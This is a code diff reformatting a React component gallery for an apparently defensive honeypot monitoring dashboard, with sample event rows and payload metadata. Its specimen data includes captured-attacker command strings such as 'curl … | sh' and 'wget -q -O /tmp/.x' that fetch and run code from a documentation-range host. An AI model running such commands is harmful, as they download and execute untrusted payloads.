@@ -31,7 +31,10 @@ import { MetadataList, MetadataListItem } from '@astryxdesign/core/MetadataList'
 import { NumberInput } from '@astryxdesign/core/NumberInput'
 import { Pagination } from '@astryxdesign/core/Pagination'
 import { RadioList, RadioListItem } from '@astryxdesign/core/RadioList'
-import { SegmentedControl, SegmentedControlItem } from '@astryxdesign/core/SegmentedControl'
+import {
+  SegmentedControl,
+  SegmentedControlItem,
+} from '@astryxdesign/core/SegmentedControl'
 import { Selector } from '@astryxdesign/core/Selector'
 import { Skeleton } from '@astryxdesign/core/Skeleton'
 import { Spinner } from '@astryxdesign/core/Spinner'
@@ -45,7 +48,12 @@ import { Heading, Text } from '@astryxdesign/core/Text'
 import { TextArea } from '@astryxdesign/core/TextArea'
 import { TextInput } from '@astryxdesign/core/TextInput'
 import { Token } from '@astryxdesign/core/Token'
-import { ArrowDownTrayIcon, ArrowTopRightOnSquareIcon, MagnifyingGlassIcon, WrenchScrewdriverIcon } from '@heroicons/react/24/outline'
+import {
+  ArrowDownTrayIcon,
+  ArrowTopRightOnSquareIcon,
+  MagnifyingGlassIcon,
+  WrenchScrewdriverIcon,
+} from '@heroicons/react/24/outline'
 import { ActionLink } from '#/components/ActionLink'
 
 export type Variant = {
@@ -73,21 +81,87 @@ const noop = () => {}
 
 // Specimen data, written inline: documentation ranges only (RFC 5737,
 // example.test), never the dashboard's data layer.
-type EventRow = { id: string; time: string; severity: string; sensor: string; source: string; detail: string }
+type EventRow = {
+  id: string
+  time: string
+  severity: string
+  sensor: string
+  source: string
+  detail: string
+}
 const EVENTS: EventRow[] = [
-  { id: '1', time: '14:02', severity: 'high', sensor: 'cowrie', source: '198.51.100.13', detail: 'curl -s http://203.0.113.251/x | sh' },
-  { id: '2', time: '14:01', severity: 'medium', sensor: 'dionaea', source: '192.0.2.44', detail: 'MSSQL login sa/sa' },
-  { id: '3', time: '14:01', severity: 'low', sensor: 'conpot-s7-1200', source: '203.0.113.9', detail: 'modbus connection' },
-  { id: '4', time: '13:59', severity: 'info', sensor: 'multipot', source: '192.0.2.200', detail: 'IMAP connection' },
+  {
+    id: '1',
+    time: '14:02',
+    severity: 'high',
+    sensor: 'cowrie',
+    source: '198.51.100.13',
+    detail: 'curl -s http://203.0.113.251/x | sh',
+  },
+  {
+    id: '2',
+    time: '14:01',
+    severity: 'medium',
+    sensor: 'dionaea',
+    source: '192.0.2.44',
+    detail: 'MSSQL login sa/sa',
+  },
+  {
+    id: '3',
+    time: '14:01',
+    severity: 'low',
+    sensor: 'conpot-s7-1200',
+    source: '203.0.113.9',
+    detail: 'modbus connection',
+  },
+  {
+    id: '4',
+    time: '13:59',
+    severity: 'info',
+    sensor: 'multipot',
+    source: '192.0.2.200',
+    detail: 'IMAP connection',
+  },
 ]
-const SEVERITY_COLOR = { high: 'red', medium: 'orange', low: 'blue', info: 'gray' } as const
-const severity = (s: string) => <Token size="sm" label={s} color={SEVERITY_COLOR[s as keyof typeof SEVERITY_COLOR]} />
+const SEVERITY_COLOR = {
+  high: 'red',
+  medium: 'orange',
+  low: 'blue',
+  info: 'gray',
+} as const
+const severity = (s: string) => (
+  <Token
+    size="sm"
+    label={s}
+    color={SEVERITY_COLOR[s as keyof typeof SEVERITY_COLOR]}
+  />
+)
 const eventColumns: TableColumn<EventRow>[] = [
-  { key: 'time', header: 'Time', width: pixel(72), renderCell: (r) => <Text type="supporting">{r.time}</Text> },
-  { key: 'severity', header: 'Severity', width: pixel(96), renderCell: (r) => severity(r.severity) },
+  {
+    key: 'time',
+    header: 'Time',
+    width: pixel(72),
+    renderCell: (r) => <Text type="supporting">{r.time}</Text>,
+  },
+  {
+    key: 'severity',
+    header: 'Severity',
+    width: pixel(96),
+    renderCell: (r) => severity(r.severity),
+  },
   { key: 'sensor', header: 'Sensor', width: pixel(140) },
-  { key: 'source', header: 'Source', width: pixel(140), renderCell: (r) => <Link href="#">{r.source}</Link> },
-  { key: 'detail', header: 'Detail', width: proportional(1), renderCell: (r) => <Text type="code">{r.detail}</Text> },
+  {
+    key: 'source',
+    header: 'Source',
+    width: pixel(140),
+    renderCell: (r) => <Link href="#">{r.source}</Link>,
+  },
+  {
+    key: 'detail',
+    header: 'Detail',
+    width: proportional(1),
+    renderCell: (r) => <Text type="code">{r.detail}</Text>,
+  },
 ]
 
 const DECOMPILED = `void main(int argc, char **argv) {
@@ -117,9 +191,14 @@ export const GROUPS: SpecimenGroup[] = [
                 <Heading level={1}>Event explorer</Heading>
                 <Heading level={2}>Activity, last 24h</Heading>
                 <Heading level={3}>Ingestion freshness</Heading>
-                <Text>Every normalized honeypot event, newest first. Filter by source, sensor, service, or time window.</Text>
+                <Text>
+                  Every normalized honeypot event, newest first. Filter by
+                  source, sensor, service, or time window.
+                </Text>
                 <Text type="supporting">3,094 records · page 1 of 62</Text>
-                <Text type="code">wget -q -O /tmp/.x http://203.0.113.251/x</Text>
+                <Text type="code">
+                  wget -q -O /tmp/.x http://203.0.113.251/x
+                </Text>
               </VStack>
             ),
           },
@@ -182,16 +261,41 @@ export const GROUPS: SpecimenGroup[] = [
               <VStack gap={3}>
                 <HStack gap={2} wrap="wrap">
                   <Button label="Generate report" variant="primary" size="sm" />
-                  <Button label="CSV" variant="secondary" size="sm" icon={<Icon icon={ArrowDownTrayIcon} size="sm" />} />
-                  <Button label="Operator actions" variant="secondary" size="sm" icon={<Icon icon={WrenchScrewdriverIcon} size="sm" />} />
+                  <Button
+                    label="CSV"
+                    variant="secondary"
+                    size="sm"
+                    icon={<Icon icon={ArrowDownTrayIcon} size="sm" />}
+                  />
+                  <Button
+                    label="Operator actions"
+                    variant="secondary"
+                    size="sm"
+                    icon={<Icon icon={WrenchScrewdriverIcon} size="sm" />}
+                  />
                   <Button label="Unpin" variant="ghost" size="sm" />
                   <Button label="Discard" variant="destructive" size="sm" />
                 </HStack>
                 <HStack gap={2} wrap="wrap">
-                  <IconButton label="Open in" variant="ghost" size="sm" icon={<Icon icon={ArrowTopRightOnSquareIcon} size="sm" />} />
+                  <IconButton
+                    label="Open in"
+                    variant="ghost"
+                    size="sm"
+                    icon={<Icon icon={ArrowTopRightOnSquareIcon} size="sm" />}
+                  />
                   <Button label="Send report" isLoading size="sm" />
-                  <Button label="Disabled" isDisabled size="sm" variant="secondary" />
-                  <Button label="Evidence handling" variant="secondary" size="sm" elevation="med" />
+                  <Button
+                    label="Disabled"
+                    isDisabled
+                    size="sm"
+                    variant="secondary"
+                  />
+                  <Button
+                    label="Evidence handling"
+                    variant="secondary"
+                    size="sm"
+                    elevation="med"
+                  />
                 </HStack>
               </VStack>
             ),
@@ -211,7 +315,8 @@ export const GROUPS: SpecimenGroup[] = [
             render: () => (
               <VStack gap={3}>
                 <Text>
-                  Source <Link href="#">198.51.100.13</Link> delivered <Link href="#">320cbb5e902f…</Link>.
+                  Source <Link href="#">198.51.100.13</Link> delivered{' '}
+                  <Link href="#">320cbb5e902f…</Link>.
                 </Text>
                 <HStack gap={2} wrap="wrap">
                   <ActionLink href="#">Event explorer</ActionLink>
@@ -272,10 +377,29 @@ export const GROUPS: SpecimenGroup[] = [
             note: 'As the pages use them.',
             render: () => (
               <VStack gap={2}>
-                <Banner status="info" title="12 events with no source address" description="They arrived over the tunnel with no recoverable client address." />
-                <Banner status="success" title="Report filed" description="It lands with the operators." endContent={<ActionLink href="#">Open the report</ActionLink>} />
-                <Banner status="warning" title="Unsaved changes in Branding" description="They are staged, not saved." />
-                <Banner status="error" title="Not queued" description="The backend did not answer." isDismissable onDismiss={noop} />
+                <Banner
+                  status="info"
+                  title="12 events with no source address"
+                  description="They arrived over the tunnel with no recoverable client address."
+                />
+                <Banner
+                  status="success"
+                  title="Report filed"
+                  description="It lands with the operators."
+                  endContent={<ActionLink href="#">Open the report</ActionLink>}
+                />
+                <Banner
+                  status="warning"
+                  title="Unsaved changes in Branding"
+                  description="They are staged, not saved."
+                />
+                <Banner
+                  status="error"
+                  title="Not queued"
+                  description="The backend did not answer."
+                  isDismissable
+                  onDismiss={noop}
+                />
               </VStack>
             ),
           },
@@ -291,7 +415,13 @@ export const GROUPS: SpecimenGroup[] = [
             key: 'A',
             title: 'With icon and next step',
             note: 'The search page before a query.',
-            render: () => <EmptyState icon={<Icon icon={MagnifyingGlassIcon} size="lg" />} title="Search everything" description="Try an IP prefix like 198.51, a username like root, or a family like Mirai." />,
+            render: () => (
+              <EmptyState
+                icon={<Icon icon={MagnifyingGlassIcon} size="lg" />}
+                title="Search everything"
+                description="Try an IP prefix like 198.51, a username like root, or a family like Mirai."
+              />
+            ),
           },
         ],
       },
@@ -334,7 +464,15 @@ export const GROUPS: SpecimenGroup[] = [
             key: 'A',
             title: 'Event explorer rows',
             note: 'Compact density, hover tint.',
-            render: () => <Table data={EVENTS} columns={eventColumns} idKey="id" density="compact" hasHover />,
+            render: () => (
+              <Table
+                data={EVENTS}
+                columns={eventColumns}
+                idKey="id"
+                density="compact"
+                hasHover
+              />
+            ),
           },
         ],
       },
@@ -350,9 +488,18 @@ export const GROUPS: SpecimenGroup[] = [
             note: 'Search results, tool-call traces.',
             render: () => (
               <List density="compact" hasDividers>
-                <ListItem label="198.51.100.13" description="AS64500 Example Hosting · NL · 412 events" />
-                <ListItem label="192.0.2.44" description="AS64501 Example Transit · US · 88 events" />
-                <ListItem label="203.0.113.9" description="AS64502 Example Cloud · DE · 12 events" />
+                <ListItem
+                  label="198.51.100.13"
+                  description="AS64500 Example Hosting · NL · 412 events"
+                />
+                <ListItem
+                  label="192.0.2.44"
+                  description="AS64501 Example Transit · US · 88 events"
+                />
+                <ListItem
+                  label="203.0.113.9"
+                  description="AS64502 Example Cloud · DE · 12 events"
+                />
               </List>
             ),
           },
@@ -370,8 +517,12 @@ export const GROUPS: SpecimenGroup[] = [
             note: 'Payload details.',
             render: () => (
               <MetadataList label={{ position: 'start', width: 136 }}>
-                <MetadataListItem label="File type">ELF 32-bit LSB executable, arm</MetadataListItem>
-                <MetadataListItem label="Size">1,931,545 bytes</MetadataListItem>
+                <MetadataListItem label="File type">
+                  ELF 32-bit LSB executable, arm
+                </MetadataListItem>
+                <MetadataListItem label="Size">
+                  1,931,545 bytes
+                </MetadataListItem>
                 <MetadataListItem label="MD5">
                   <Text type="code">fb89608e10929d300d567625632d2881</Text>
                 </MetadataListItem>
@@ -384,13 +535,20 @@ export const GROUPS: SpecimenGroup[] = [
         id: 'code',
         name: 'Code block',
         uses: 'CodeBlock',
-        rule: 'Every code block wraps; colors come from the palette\'s syntax theme.',
+        rule: "Every code block wraps; colors come from the palette's syntax theme.",
         variants: [
           {
             key: 'A',
             title: 'Wrapped, palette syntax',
             note: 'Decompiled code from a Ghidra result.',
-            render: () => <CodeBlock isWrapped code={DECOMPILED} language="c" maxHeight={240} />,
+            render: () => (
+              <CodeBlock
+                isWrapped
+                code={DECOMPILED}
+                language="c"
+                maxHeight={240}
+              />
+            ),
           },
         ],
       },
@@ -403,7 +561,7 @@ export const GROUPS: SpecimenGroup[] = [
           {
             key: 'A',
             title: 'KPI tiles',
-            note: 'The overview\'s headline numbers.',
+            note: "The overview's headline numbers.",
             render: () => (
               <Grid columns={{ minWidth: 160, repeat: 'fit' }} gap={3}>
                 <Card>
@@ -442,10 +600,37 @@ export const GROUPS: SpecimenGroup[] = [
             note: 'Report a problem and the admin limits.',
             render: () => (
               <VStack gap={3}>
-                <TextInput label="Search" placeholder="IP, session, hash, credential, command…" value="" onChange={noop} />
-                <TextArea label="What did you expect?" rows={2} value="" onChange={noop} status={{ type: 'error', message: 'Say what you expected, so the report can be acted on.' }} />
-                <NumberInput label="Export cap" min={100} max={100_000} step={500} units="rows" value={10_000} onChange={noop} />
-                <FieldStatus type="error" variant="detached" message="Not saved: the backend did not answer." />
+                <TextInput
+                  label="Search"
+                  placeholder="IP, session, hash, credential, command…"
+                  value=""
+                  onChange={noop}
+                />
+                <TextArea
+                  label="What did you expect?"
+                  rows={2}
+                  value=""
+                  onChange={noop}
+                  status={{
+                    type: 'error',
+                    message:
+                      'Say what you expected, so the report can be acted on.',
+                  }}
+                />
+                <NumberInput
+                  label="Export cap"
+                  min={100}
+                  max={100_000}
+                  step={500}
+                  units="rows"
+                  value={10_000}
+                  onChange={noop}
+                />
+                <FieldStatus
+                  type="error"
+                  variant="detached"
+                  message="Not saved: the backend did not answer."
+                />
               </VStack>
             ),
           },
@@ -473,15 +658,39 @@ export const GROUPS: SpecimenGroup[] = [
                     { value: 'ocean', label: 'Ocean' },
                   ]}
                 />
-                <SegmentedControl label="Density" value="comfortable" onChange={noop}>
-                  <SegmentedControlItem value="comfortable" label="Comfortable" />
+                <SegmentedControl
+                  label="Density"
+                  value="comfortable"
+                  onChange={noop}
+                >
+                  <SegmentedControlItem
+                    value="comfortable"
+                    label="Comfortable"
+                  />
                   <SegmentedControlItem value="compact" label="Compact" />
                 </SegmentedControl>
                 <Switch label="High contrast" value={false} onChange={noop} />
-                <CheckboxInput label="Include a snapshot of this page" description="Credentials, tokens and cookies are removed first." value onChange={noop} />
-                <RadioList label="What kind of token" value="dns" onChange={noop}>
-                  <RadioListItem value="dns" label="DNS" description="Fires when the name is resolved." />
-                  <RadioListItem value="web" label="Web bug" description="Fires when the URL is fetched." />
+                <CheckboxInput
+                  label="Include a snapshot of this page"
+                  description="Credentials, tokens and cookies are removed first."
+                  value
+                  onChange={noop}
+                />
+                <RadioList
+                  label="What kind of token"
+                  value="dns"
+                  onChange={noop}
+                >
+                  <RadioListItem
+                    value="dns"
+                    label="DNS"
+                    description="Fires when the name is resolved."
+                  />
+                  <RadioListItem
+                    value="web"
+                    label="Web bug"
+                    description="Fires when the URL is fetched."
+                  />
                 </RadioList>
               </VStack>
             ),
@@ -510,7 +719,12 @@ export const GROUPS: SpecimenGroup[] = [
                   <BreadcrumbItem isCurrent>Event explorer</BreadcrumbItem>
                 </Breadcrumbs>
                 <Pagination page={1} totalPages={62} onChange={noop} />
-                <Stepper activeStep={1} orientation="horizontal" density="compact" label="New analysis run progress">
+                <Stepper
+                  activeStep={1}
+                  orientation="horizontal"
+                  density="compact"
+                  label="New analysis run progress"
+                >
                   <Step step={0} label="Sample" />
                   <Step step={1} label="Analyzers" />
                   <Step step={2} label="Review" />
@@ -566,10 +780,18 @@ export const GROUPS: SpecimenGroup[] = [
               <Dialog isOpen isInline onOpenChange={noop} width={440}>
                 <Layout
                   padding={4}
-                  header={<DialogHeader title="Discard changes?" onOpenChange={noop} hasDivider={false} />}
+                  header={
+                    <DialogHeader
+                      title="Discard changes?"
+                      onOpenChange={noop}
+                      hasDivider={false}
+                    />
+                  }
                   content={
                     <LayoutContent>
-                      <Text>What you entered in this dialog has not been saved.</Text>
+                      <Text>
+                        What you entered in this dialog has not been saved.
+                      </Text>
                     </LayoutContent>
                   }
                   footer={
